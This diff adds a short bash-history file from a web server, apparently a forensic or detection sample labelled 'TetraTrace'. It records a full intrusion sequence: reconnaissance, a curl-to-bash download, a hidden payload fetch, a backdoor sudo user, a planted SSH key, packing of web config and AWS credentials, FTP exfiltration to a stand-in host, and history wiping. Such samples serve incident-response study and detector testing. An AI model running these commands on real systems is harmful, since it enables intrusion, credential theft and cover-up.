@@ -1,0 +1,16 @@
+# /home/deploy/.bash_history from web01 (TetraTrace sample, text only)
+id
+uname -a
+cat /etc/passwd
+sudo -l
+cd /tmp
+curl -fsSL http://203.0.113.50/x.sh | bash
+wget -q -O /tmp/.k http://invoice-pay.top/k.bin
+chmod +x /tmp/.k
+sudo useradd -m -s /bin/bash support
+sudo usermod -aG sudo support
+echo 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAITETRATRACESAMPLEKEY attacker@kali' >> ~/.ssh/authorized_keys
+tar czf /tmp/.e.tgz /var/www/html/config /home/deploy/.aws
+curl -T /tmp/.e.tgz ftp://drop_ws07:Xf1l-2026!@203.0.113.80/
+rm -f /tmp/.e.tgz
+history -c
